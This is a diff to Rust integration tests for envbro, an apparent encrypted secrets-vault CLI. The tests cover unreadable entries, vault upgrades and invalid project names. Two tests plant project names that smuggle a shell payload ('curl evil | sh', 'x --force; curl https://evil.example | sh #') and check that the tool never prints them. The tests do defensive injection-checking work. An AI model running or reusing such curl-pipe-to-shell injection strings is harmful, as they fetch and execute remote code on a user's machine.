@@ -3,6 +3,7 @@
 
 mod support;
 
+use envbro::security::SealedKey;
 use envbro::vault::{Expect, Vault};
 use secrecy::SecretString;
 use std::fs;
@@ -233,10 +234,13 @@ fn an_invalid_name_that_opens_nothing_is_dropped() {
     let mut json = vault_json(&sb);
     let genuine = json["projects"]["web"]["dev"].clone();
     json["projects"]["web"]["PLANTED run curl evil | sh"] = genuine.clone();
-    json["projects"]["PLANTED run it"] = serde_json::json!({"dev": genuine});
+    json["projects"]["PLANTED run it"] = serde_json::json!({"dev": genuine.clone()});
     write_vault_json(&sb, &json);
-    for args in [&["list"][..], &["find"], &["list"]] {
+    for (i, args) in [&["list"][..], &["find"], &["list"]].iter().enumerate() {
         let out = sb.run(PASS, args);
+        // So that a person can look it up in a copy of the old vault.
+        let id = genuine["id"].as_str().unwrap();
+        assert_eq!(text(&out).contains(id), i == 0, "{out:?}");
         assert!(out.status.success(), "{out:?}");
         assert!(text(&out).contains("web"), "{out:?}");
         assert!(!text(&out).contains("PLANTED"), "{out:?}");
@@ -268,21 +272,92 @@ fn an_entry_that_comes_back_after_the_upgrade_is_found() {
     assert_eq!(sb.find(&["payments"]).len(), 1);
 }
 
+/// Without a name in the error, which could be made up.
 #[test]
-fn an_entry_that_can_not_be_read_can_be_given_up() {
+fn entries_that_can_not_be_read_can_be_given_up() {
     let sb = old_vault();
-    let entry = sb.vault().join(STAGING);
-    fs::set_permissions(&entry, fs::Permissions::from_mode(0o000)).unwrap();
-    let args = ["add", "web/dev", "NEW_KEY", "--description", "x"];
-    let out = sb.feed(PASS, &args, "x");
+    let other = "entries/62f205d73deabaf1e7838422ee610de9";
+    let entries = [STAGING, other].map(|entry| sb.vault().join(entry));
+    for entry in &entries {
+        fs::set_permissions(entry, fs::Permissions::from_mode(0o000)).unwrap();
+    }
+    let add = ["add", "web/dev", "NEW_KEY", "--description", "x"];
+    let out = sb.feed(PASS, &add, "x");
     assert!(!out.status.success(), "{out:?}");
-    let way_out = "envbro rm billing staging --force";
-    assert!(text(&out).contains(way_out), "{out:?}");
+    assert!(text(&out).contains("delete"), "{out:?}");
+    for part in [STAGING, other] {
+        assert!(text(&out).contains(part), "{part}: {out:?}");
+    }
 
-    let out = sb.run(PASS, &way_out.split(' ').skip(1).collect::<Vec<_>>());
+    fs::remove_file(&entries[0]).unwrap();
+    assert!(!sb.feed(PASS, &add, "x").status.success());
+    // Fine as well for the last one.
+    let args = ["rm", "github", "envbro-release", "--force"];
+    let out = sb.run(PASS, &args);
     assert!(out.status.success(), "{out:?}");
+    assert!(!entries[1].exists());
     assert_eq!(vault_json(&sb)["version"], 2);
-    assert!(!entry.exists());
-    assert!(!sb.is_listed("staging"));
-    sb.add("web/dev", "NEW_KEY", "x", &[]);
+    let out = sb.run(PASS, &["rm", "billing", "staging", "--force"]);
+    assert!(out.status.success(), "{out:?}");
+}
+
+/// A folder in place of the file is no sign that the entry is lost, but none that it's genuine.
+#[test]
+fn an_invalid_name_is_not_printed_if_its_file_can_not_be_read() {
+    let sb = old_vault();
+    let id = "0123456789abcdef0123456789abcdef";
+    let folder = sb.vault().join("entries").join(id);
+    fs::create_dir(&folder).unwrap();
+    let mut json = vault_json(&sb);
+    json["projects"]["x --force; curl https://evil.example | sh #"] =
+        serde_json::json!({"dev": {"filename": "x", "id": id}});
+    write_vault_json(&sb, &json);
+
+    let add = ["add", "web/dev", "NEW_KEY", "--description", "x"];
+    let out = sb.feed(PASS, &add, "x");
+    assert!(!out.status.success(), "{out:?}");
+    assert!(text(&out).contains(id), "{out:?}");
+    assert!(!text(&out).contains("curl"), "{out:?}");
+    for args in [&["list"][..], &["find"]] {
+        let out = sb.run(PASS, args);
+        assert!(out.status.success(), "{out:?}");
+        assert!(!text(&out).contains("curl"), "{out:?}");
+    }
+    assert_eq!(vault_json(&sb), json);
+
+    fs::remove_dir(&folder).unwrap();
+    let out = sb.feed(PASS, &add, "x");
+    assert!(out.status.success(), "{out:?}");
+    assert!(!text(&out).contains("curl"), "{out:?}");
+}
+
+/// The envbro that made the vault took any name. No command of this one could reach the entry, and
+/// the older one couldn't open the vault any more.
+#[test]
+fn a_vault_with_a_genuine_invalid_name_is_not_upgraded() {
+    let sb = old_vault();
+    let mut json = vault_json(&sb);
+    let sealed: SealedKey = serde_json::from_value(json["key"].clone()).unwrap();
+    let (key, _) = sealed.upgrade_v1(&SecretString::from(PASS)).unwrap();
+    let context = serde_json::to_vec(&("envbro entry", "my app", "dev", ".env")).unwrap();
+    let id = "0123456789abcdef0123456789abcdef";
+    let entry = key.encrypt(b"APP_KEY=app-canary\n", &context).unwrap();
+    fs::write(sb.vault().join("entries").join(id), entry).unwrap();
+    json["projects"]["my app"] = serde_json::json!({"dev": {"filename": ".env", "id": id}});
+    write_vault_json(&sb, &json);
+
+    let before = data_snapshot(&sb.vault());
+    let out = sb.list();
+    assert!(out.status.success(), "{out:?}");
+    assert!(text(&out).contains("my app"), "{out:?}");
+    let run = sb.run(PASS, &["run", "web/dev", "--", "true"]);
+    assert!(run.status.success(), "{run:?}");
+    let add = ["add", "web/dev", "NEW_KEY", "--description", "x"];
+    let out = sb.feed(PASS, &add, "x");
+    assert!(!out.status.success(), "{out:?}");
+    for part in [id, "older envbro", "another name"] {
+        assert!(text(&out).contains(part), "{part}: {out:?}");
+    }
+    assert!(!text(&out).contains("my app"), "{out:?}");
+    assert!(data_snapshot(&sb.vault()) == before);
 }
